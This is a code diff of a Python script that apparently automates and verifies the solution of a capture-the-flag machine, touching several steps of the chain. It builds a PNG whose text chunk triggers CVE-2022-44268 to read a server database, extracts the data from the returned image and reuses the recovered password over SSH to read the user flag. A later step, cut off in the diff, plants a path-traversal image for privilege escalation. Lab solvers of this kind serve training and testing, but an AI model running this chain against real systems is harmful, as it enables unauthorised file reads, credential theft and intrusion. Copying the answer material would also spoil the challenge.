@@ -35,7 +35,7 @@ def make_png(profile_path: str | None = None) -> bytes:
     png = bytearray(bytes.fromhex("89504e470d0a1a0a"))
     png += png_chunk(b"IHDR", struct.pack(">IIBBBBB", 1, 1, 8, 6, 0, 0, 0))
     if profile_path is not None:
-        png += png_chunk(b"tEXt", b"profile\0" + profile_path.encode())
+        png += png_chunk(b"tEXt", b"profile" + bytes([0]) + profile_path.encode())
     png += png_chunk(b"IDAT", zlib.compress(bytes.fromhex("00000000ff")))
     png += png_chunk(b"IEND", b"")
     return bytes(png)
@@ -72,9 +72,9 @@ def recover_profile(png_data: bytes) -> bytes:
         kind = png_data[offset + 4:offset + 8]
         payload = png_data[offset + 8:offset + 8 + size]
         offset += size + 12
-        if kind != b"zTXt" or b"\0" not in payload:
+        if kind != b"zTXt" or bytes([0]) not in payload:
             continue
-        keyword, rest = payload.split(b"\0", 1)
+        keyword, rest = payload.split(bytes([0]), 1)
         if not keyword.startswith(b"Raw profile type") or len(rest) < 2 or rest[0] != 0:
             continue
         try:
@@ -82,7 +82,7 @@ def recover_profile(png_data: bytes) -> bytes:
             lines = text.splitlines()
             hex_lines = [line.strip() for line in lines[2:] if re.fullmatch(r"[0-9a-fA-F ]+", line.strip())]
             raw = bytes.fromhex("".join(hex_lines))
-            if raw.startswith(b"SQLite format 3\0"):
+            if raw.startswith(b"SQLite format 3" + bytes([0])):
                 return raw
         except (ValueError, zlib.error):
             continue
@@ -101,7 +101,7 @@ def ssh_emily(password: str, command: str) -> str:
 
 def main() -> None:
     for name, value in (("User", EXPECTED_USER), ("Root", EXPECTED_ROOT)):
-        if not re.fullmatch(r"TTP\{[a-z2-7]{16}\}", value):
+        if not re.fullmatch("TTP[{][a-z2-7]{16}[}]", value):
             raise SystemExit(f"{name} Flag format is invalid")
 
     print("[1/5] Confirm the exposed Git repository is real and readable")
@@ -113,6 +113,7 @@ def main() -> None:
     assert "[core]" in config.text
     packs = requests.get(BASE + "/.git/objects/info/packs", timeout=15)
     packs.raise_for_status()
+    assert packs.text.startswith("P pack-"), packs.text
     print("PASS: .git/HEAD, config and object pack index are served")
 
     print("[2/5] Upload a PNG carrying a CVE-2022-44268 profile read request")
@@ -136,9 +137,11 @@ def main() -> None:
     print("[3/5] Reuse the recovered database credential against real OpenSSH")
     identity = ssh_emily(password, "id -un")
     assert identity == "emily", identity
+    boundary = ssh_emily(password, "test ! -r /var/db/pilgrimage && test ! -r /root/root.txt && echo boundary-ok")
+    assert boundary == "boundary-ok", boundary
     user_flag = ssh_emily(password, "cat /home/emily/user.txt")
     assert user_flag == EXPECTED_USER, "User Flag mismatch"
-    print("PASS: SSH authentication and User Flag")
+    print("PASS: SSH authentication, privilege boundary and User Flag")
 
     print("[4/5] Place a PFS traversal image in the watched upload directory")
     with tempfile.TemporaryDirectory() as temporary:
